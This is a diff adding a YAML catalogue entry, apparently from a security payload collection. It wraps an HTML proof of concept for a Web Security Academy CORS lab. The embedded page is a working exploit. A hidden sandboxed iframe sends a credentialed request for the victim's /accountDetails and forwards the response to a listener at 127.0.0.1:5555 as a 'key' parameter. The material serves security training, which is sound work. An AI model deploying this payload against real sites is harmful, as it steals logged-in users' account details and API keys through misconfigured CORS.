@@ -1,0 +1,42 @@
+id: wsa/cors/lab-02/cors-lab-02.html
+title: cors-lab-02.html
+category: Payloads
+tool: null
+vuln_class: Cors
+tags:
+- wsa
+- cors
+- html
+source_repo: Web-Security-Academy-Series
+source_path: cors/lab-02/cors-lab-02.html
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/cors/lab-02/cors-lab-02.html
+source_license: GPL-3.0-or-later
+upstream_hash: 277e5ae5819e5d7e66d862b38b6a48477b5ff2fbbc3c2bcb9da05b455c92cfb1
+ingest_hash: 814e5c551865d4a40f4e97a0b20c127fed5193a4410eeab25c3d7da047a794ce
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  # cors-lab-02.html
+
+  ```html
+  <html>
+      <body>
+          <iframe style="display: none;" sandbox="allow-scripts" srcdoc="
+          <script>
+              var xhr = new XMLHttpRequest();
+              var url = 'https://ac371f531f693ef3c07b84de00630017.web-security-academy.net'
+
+              xhr.onreadystatechange = function() {
+                  if (xhr.readyState == XMLHttpRequest.DONE) {
+                      fetch('http://127.0.0.1:5555/log?key=' + xhr.responseText)
+                  }
+              }
+
+              xhr.open('GET', url + '/accountDetails', true);
+              xhr.withCredentials = true;
+              xhr.send(null);
+          </script>"></iframe>
+      </body>
+  </html>
+  ```
